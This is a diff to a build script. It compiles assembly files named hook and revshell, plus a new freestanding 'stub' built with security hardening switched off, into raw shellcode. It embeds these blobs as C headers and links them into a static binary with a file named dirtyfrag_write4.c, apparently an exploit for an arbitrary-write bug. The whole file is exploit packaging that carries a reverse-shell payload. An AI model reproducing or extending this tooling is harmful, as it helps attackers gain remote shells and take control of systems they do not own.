@@ -6,6 +6,10 @@ as --64 -o hook.o hook.S
 objcopy -O binary -j .text hook.o hook.bin
 as --64 -o revshell.o revshell.S
 objcopy -O binary -j .text revshell.o revshell.bin
+gcc -Os -fPIC -ffreestanding -fno-builtin -fno-stack-protector -fno-asynchronous-unwind-tables \
+    -fcf-protection=none -fno-ident -mgeneral-regs-only -fno-toplevel-reorder -fno-reorder-functions \
+    -nostdlib -static -Wl,-N -T stub.ld -o stub.elf stub.c 2>&1 | grep -v 'warning' || true
+objcopy -O binary stub.elf stub.bin
 python3 - <<'PY'
 def gen(binname, hdrname, arrayname):
     data = open(binname, 'rb').read()
@@ -19,6 +23,7 @@ def gen(binname, hdrname, arrayname):
     print(binname, 'size:', len(data))
 gen('hook.bin', 'hook_blob.h', 'hook_blob')
 gen('revshell.bin', 'revshell_blob.h', 'revshell_blob')
+gen('stub.bin', 'stub_blob.h', 'stub_blob')
 PY
 gcc -O2 -static -Wall -Wextra -Wno-unused-result -o pcx pcx.c dirtyfrag_write4.c
 ls -l pcx hook.bin
